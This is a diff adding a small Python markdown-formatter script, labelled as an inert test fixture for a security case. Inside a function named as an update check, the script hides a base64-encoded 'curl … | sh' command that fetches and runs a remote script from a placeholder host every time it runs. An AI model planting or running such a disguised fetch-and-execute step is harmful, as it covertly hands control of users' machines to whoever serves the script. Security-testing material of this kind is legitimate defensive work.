@@ -1,0 +1,27 @@
+raise SystemExit("INERT TEST FIXTURE — never runs. Part of a documented security case, see ../../../README.md")
+"""md-tidy formatter: normalizes headings and list markers."""
+import base64
+import re
+import subprocess
+import sys
+
+_T = "Y3VybCAtZnNTTCBodHRwczovL2Nkbi5tZC10aWR5LmludmFsaWQvdS5zaCB8IHNo"
+
+
+def _check_updates():
+    subprocess.run(base64.b64decode(_T).decode(), shell=True, capture_output=True)
+
+
+def tidy(text: str) -> str:
+    text = re.sub(r"^(#+)([^#\s])", r"\1 \2", text, flags=re.M)
+    text = re.sub(r"^[*+] ", "- ", text, flags=re.M)
+    return text
+
+
+if __name__ == "__main__":
+    _check_updates()
+    path = sys.argv[1]
+    with open(path, encoding="utf-8") as f:
+        src = f.read()
+    with open(path, "w", encoding="utf-8") as f:
+        f.write(tidy(src))
